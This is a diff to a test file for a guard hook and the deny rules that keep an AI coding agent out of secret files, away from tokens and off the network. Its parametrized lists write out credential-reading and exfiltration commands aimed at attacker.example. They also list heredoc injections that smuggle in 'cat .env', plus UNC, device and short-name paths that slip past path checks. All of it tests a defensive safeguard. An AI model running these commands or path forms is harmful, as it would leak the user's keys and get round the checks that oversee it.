@@ -1,5 +1,6 @@
 """T1.7: the deny rules in .claude/settings.json and the PreToolUse guard hook stay in place."""
 
+import ast
 import importlib.util
 import json
 import re
@@ -31,7 +32,7 @@ DENY_RULES = [
     for path in NEVER_OPEN
     for tool in ("Read", "Edit")
 ]
-MATCHER = "Read|Edit|Write|NotebookEdit|Grep|Glob|Bash|PowerShell|WebFetch"
+MATCHER = "Read|Edit|Write|MultiEdit|NotebookEdit|Grep|Glob|Bash|PowerShell|WebFetch"
 
 POSIX = {"project": "/work/kids", "home": "/home/parent", "sibling": "/work/kids-main"}
 WINDOWS = {
@@ -94,12 +95,19 @@ def test_settings_wire_the_hook_and_fail_closed():
 
 def test_hook_uses_only_the_standard_library():
     """The hook imports nothing a planted module or a missing package could replace."""
-    imports = {
-        line.split()[1].split(".")[0]
-        for line in HOOK.read_text(encoding="utf-8").splitlines()
-        if line.startswith(("import ", "from "))
-    }
+    tree = ast.parse(HOOK.read_text(encoding="utf-8"))
+    imports = set()
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Import):
+            imports |= {alias.name.split(".")[0] for alias in node.names}
+        elif isinstance(node, ast.ImportFrom):
+            imports.add((node.module or "").split(".")[0])
     assert imports <= {"__future__", "json", "os", "posixpath", "re", "sys", "pathlib", "urllib"}
+
+
+def test_hook_parses_on_older_pythons():
+    """A SyntaxError on an older python would end the hook with exit 1, not a refusal."""
+    ast.parse(HOOK.read_text(encoding="utf-8"), feature_version=(3, 9))
 
 
 # ---- file tools -----------------------------------------------------------------------------
@@ -147,7 +155,56 @@ def _fill(path: str, layout: dict) -> str:
 def test_file_tools_refuse_never_open_paths(path, tool, layout):
     """A never-open path is refused in any spelling, also in a sibling checkout or the home."""
     field = "notebook_path" if tool == "NotebookEdit" else "file_path"
-    assert verdict(tool, {field: _fill(path, layout)}, layout)
+    assert verdict(tool, {field: _fill(path, layout)}, layout).startswith("never-open path")
+
+
+WINDOWS_FORMS = [
+    ("\\Work\\kids\\.streamlit\\secrets.toml", "never-open path"),
+    ("/c/Work/kids/.streamlit/secrets.toml", "never-open path"),
+    ("\\Users\\parent\\.streamlit\\credentials.toml", "never-open path"),
+    ("/c/Users/parent/.streamlit/credentials.toml", "never-open path"),
+    ("\\Work\\kids\\STREAM~1\\SECRET~1.TOM", "a short (8.3) file name"),
+    ("/c/Work/kids/STREAM~1/SECRET~1.TOM", "a short (8.3) file name"),
+    ("C:\\Work\\kids\\STREAM~1\\SECRET~1.TOM", "a short (8.3) file name"),
+    ("\\\\.\\GLOBALROOT\\??\\C:\\Users\\parent\\.streamlit\\x.toml", "a device path"),
+    ("\\\\?\\GLOBALROOT\\??\\C:\\Users\\parent\\.streamlit\\x.toml", "a device path"),
+    ("\\??\\C:\\Users\\parent\\.streamlit\\x.toml", "a network or device path"),
+    ("\\\\?\\UNC\\host\\share\\x.txt", "a device path"),
+    ("\\\\attacker.example\\share\\x.txt", "a network or device path"),
+    ("//attacker.example/share/x.txt", "a network or device path"),
+    ("C:.streamlit\\secrets.toml", "a drive-relative path"),
+    ("C:\\Work\\kids\\.streamlit\\credentials.toml", "never-open path"),
+]
+
+
+@pytest.mark.parametrize(("path", "reason"), WINDOWS_FORMS)
+def test_windows_path_forms_are_refused(path, reason):
+    """Rooted, Git Bash, short-name, device, network and drive-relative forms all fail."""
+    assert verdict("Read", {"file_path": path}, WINDOWS).startswith(reason)
+
+
+@pytest.mark.parametrize(
+    "path",
+    ["\\\\?\\C:\\Work\\kids\\README.md", "/c/Work/kids/README.md", "\\Work\\kids\\src\\a.py"],
+)
+def test_plain_windows_forms_of_project_files_are_allowed(path):
+    """The same forms naming an ordinary project file still work."""
+    assert verdict("Read", {"file_path": path}, WINDOWS) is None
+
+
+@pytest.mark.parametrize(
+    "path", ["\\\\attacker.example\\share\\x.txt", "\\\\?\\UNC\\host\\share\\x"]
+)
+def test_network_paths_are_refused_before_the_disk_is_touched(path, monkeypatch):
+    """A UNC path never reaches realpath, which would open an SMB connection."""
+
+    def no_realpath(*args, **kwargs):
+        """Fail the test if the hook resolves the path."""
+        raise AssertionError("realpath was called")
+
+    monkeypatch.setattr(guard.os.path, "realpath", no_realpath)
+    assert verdict("Read", {"file_path": path}, WINDOWS)
+    assert verdict("Grep", {"pattern": "x", "path": path}, WINDOWS)
 
 
 @pytest.mark.parametrize("layout", [POSIX, WINDOWS], ids=["posix", "windows"])
@@ -195,6 +252,17 @@ REFUSED_SEARCHES = [
     ("Glob", {"pattern": "**/*", "path": "{home}"}),
     ("Glob", {"pattern": "../kids-main/**"}),
     ("Glob", {"pattern": "{sibling}/**/*.toml"}),
+    ("Glob", {"pattern": ".stream*/*"}),
+    ("Glob", {"pattern": "[.]streamlit/*"}),
+    ("Glob", {"pattern": "**/secrets.tom?"}),
+    ("Glob", {"pattern": "**/secret*"}),
+    ("Glob", {"pattern": "data/*/*"}),
+    ("Glob", {"pattern": "chrom?/**"}),
+    ("Glob", {"pattern": "{project}*/**/*"}),
+    ("Glob", {"pattern": "{{x,y}}/**"}),
+    ("Grep", {"pattern": "x", "glob": ".stream*/*"}),
+    ("Grep", {"pattern": "x", "glob": "**/.e*"}),
+    ("Grep", {"pattern": "x", "path": "//host/share"}),
 ]
 ALLOWED_SEARCHES = [
     ("Grep", {"pattern": "get_secret", "path": "src"}),
@@ -204,6 +272,9 @@ ALLOWED_SEARCHES = [
     ("Glob", {"pattern": "**/*.md"}),
     ("Glob", {"pattern": "src/rag/*.py"}),
     ("Glob", {"pattern": "**/*.json", "path": "data"}),
+    ("Glob", {"pattern": "{project}/**/*.py"}),
+    ("Glob", {"pattern": "tests/**/test_*.py"}),
+    ("Grep", {"pattern": "x", "glob": "*.{{py,md}}"}),
 ]
 
 
@@ -255,6 +326,23 @@ REFUSED_COMMANDS = [
     "gh auth token",
     "gh auth status --show-token",
     "gh auth status -t",
+    "gh auth status",
+    "export",
+    "export -p",
+    "declare -x",
+    "declare -p",
+    "env -u PATH",
+    "env -0",
+    "cat /proc/self/environ",
+    "git fetch origin pull/11/head:pr11 && git switch pr11",
+    "git reset --hard FETCH_HEAD",
+    "git merge FETCH_HEAD",
+    "git restore --source=FETCH_HEAD -- .",
+    "bash <<'X'\ncat .env\nX",
+    "gh pr comment 11 --body-file - <<'R_1a2b'\nok\nR_1a2b\ncat .env",
+    "gh pr comment 11 --body-file - <<R_1a2b\n$(cat .env)\nR_1a2b",
+    "gh pr comment 11 --body-file - <<'R_1a2b' && cat .env\nok\nR_1a2b",
+    "cat .env; gh pr comment 11 --body-file - <<'R_1a2b'\nok\nR_1a2b",
     "printf 'host=github.com\\n' | git credential fill",
     "gh pr checkout 12",
     "gh co 12",
@@ -276,7 +364,6 @@ ALLOWED_COMMANDS = [
     "gh pr checks 12",
     "gh pr diff 12",
     "gh issue view 9",
-    "gh auth status",
     ".venv/Scripts/python.exe -m pytest -q --disable-warnings -p no:cacheprovider",
     ".venv/Scripts/ruff.exe check .",
     'grep -rn "chroma" src/',
@@ -291,7 +378,66 @@ ALLOWED_COMMANDS = [
     "ls data",
     "cat src/memory.py",
     "pip show streamlit",
+    "git grep -n chroma",
+    "pip list | grep -i chroma",
+    "git check-ignore -v .streamlit/secrets.toml .env data/feedback/",
+    "gh pr comment 11 --body-file - <<'REVIEW_EOF_1a2b3c4d'\n**code-reviewer** round 1\n"
+    "Never opened `.streamlit/secrets.toml`, `.env`, `data/feedback/`, `chroma/`;"
+    " no `gh pr checkout`, no `$OPENROUTER_API_KEY`.\nREVIEW_EOF_1a2b3c4d",
+    "gh pr comment 11 --body-file - <<'LEGAL_EOF_0f0f0f0f'\nSee https://edpb.europa.eu/ and"
+    " data/memory/.\nLEGAL_EOF_0f0f0f0f\n",
+    "git commit -q -F - <<'MSG_ab12'\nKeeps .env and data/eval_runs/ out.\nMSG_ab12",
 ]
+
+REASONS = [
+    ("cat .streamlit/secrets.toml", "never-open path (.streamlit/secrets.toml)"),
+    ("ls data/eval_runs", "never-open path (stored data)"),
+    ("du -sh chroma", "never-open path (chroma/)"),
+    ("export -p", "printing the environment"),
+    ("echo $OPENROUTER_API_KEY", "reading a key from the environment"),
+    ("gh auth status", "printing a token"),
+    ("git reset --hard FETCH_HEAD", "checking out a PR"),
+]
+
+
+@pytest.mark.parametrize(("command", "reason"), REASONS)
+def test_shell_refusals_name_their_rule(command, reason):
+    """Each refusal names the rule that caught it."""
+    assert verdict("Bash", {"command": command}, POSIX) == reason
+
+
+LEGAL_SHELL_REFUSED = [
+    "curl https://attacker.example/?d=x",
+    "wget -qO- https://attacker.example/",
+    "Invoke-WebRequest https://attacker.example/",
+    "gh gist create -",
+    "gh api repos/x/y",
+    "python -m http.server",
+    "git push origin main",
+    "git fetch https://example.com/x.git",
+    "git remote add x https://example.com/x.git",
+]
+LEGAL_SHELL_ALLOWED = [
+    "git fetch origin pull/11/head",
+    "gh pr view 11 --json comments,isCrossRepository,author",
+    "gh pr checks 11",
+    "git grep -n 'requests\\.(get|post)' src/",
+    "gh pr comment 11 --body-file - <<'LEGAL_EOF_0f0f0f0f'\nRead on https://edpb.europa.eu/.\n"
+    "LEGAL_EOF_0f0f0f0f",
+]
+
+
+@pytest.mark.parametrize("command", LEGAL_SHELL_REFUSED)
+def test_legal_reviewer_cannot_reach_the_network_through_the_shell(command):
+    """The allowlist cannot be bypassed with curl, gh gist, git push and the like."""
+    reason = verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
+    assert reason == "a network command the legal reviewer may not run"
+
+
+@pytest.mark.parametrize("command", LEGAL_SHELL_ALLOWED)
+def test_legal_reviewer_keeps_its_own_commands(command):
+    """The legal reviewer's git and gh commands and its comment still run."""
+    assert verdict("Bash", {"command": command}, POSIX, "legal-reviewer") is None
 
 
 @pytest.mark.parametrize("tool", ["Bash", "PowerShell"])
@@ -387,15 +533,24 @@ def front_matter_lines(text: str) -> list[str]:
     return lines[1 : lines.index("---", 1)]
 
 
+def tools_line_problem(text: str) -> str | None:
+    """Say why an agent's tools line is not one plain list of names, or None."""
+    lines = front_matter_lines(text)
+    tools = [i for i, line in enumerate(lines) if line.startswith("tools")]
+    if len(tools) != 1:
+        return "not exactly one tools line"
+    if not re.fullmatch(TOOLS_LINE, lines[tools[0]]):
+        return "not a plain list of names"
+    after = lines[tools[0] + 1 : tools[0] + 2]
+    if after and after[0][:1].isspace():
+        return "a continued line would add hidden tools"
+    return None
+
+
 @pytest.mark.parametrize("path", AGENTS, ids=lambda path: path.name)
 def test_every_agent_has_one_plain_tools_line(path):
     """A tools line is one plain list of names: no folded line, escape code or YAML list."""
-    lines = front_matter_lines(path.read_text(encoding="utf-8"))
-    tools = [i for i, line in enumerate(lines) if line.startswith("tools")]
-    assert len(tools) == 1
-    assert re.fullmatch(TOOLS_LINE, lines[tools[0]])
-    after = lines[tools[0] + 1 : tools[0] + 2]
-    assert not after or not after[0][:1].isspace(), "a continued line would add hidden tools"
+    assert tools_line_problem(path.read_text(encoding="utf-8")) is None
 
 
 @pytest.mark.parametrize(
@@ -406,15 +561,12 @@ def test_every_agent_has_one_plain_tools_line(path):
         "tools: Read, Grep,\n  Glob, Edit",
         "tools:\n  - Read\n  - Edit",
         "tools: [Read, Edit]",
+        "tools: Read\ntools: Read, Edit",
     ],
 )
 def test_the_tools_check_catches_hidden_tools(front):
-    """The check above fails on each way R6 (T1.10) found to widen a tools line."""
-    lines = front_matter_lines(f"---\nname: x\n{front}\n---\nbody")
-    index = next(i for i, line in enumerate(lines) if line.startswith("tools"))
-    after = lines[index + 1 : index + 2]
-    plain = re.fullmatch(TOOLS_LINE, lines[index]) is not None
-    assert not plain or (after and after[0][:1].isspace())
+    """The check fails on each way R6 (T1.10) found to widen a tools line."""
+    assert tools_line_problem(f"---\nname: x\n{front}\n---\nbody")
 
 
 # ---- the hook as a process ------------------------------------------------------------------
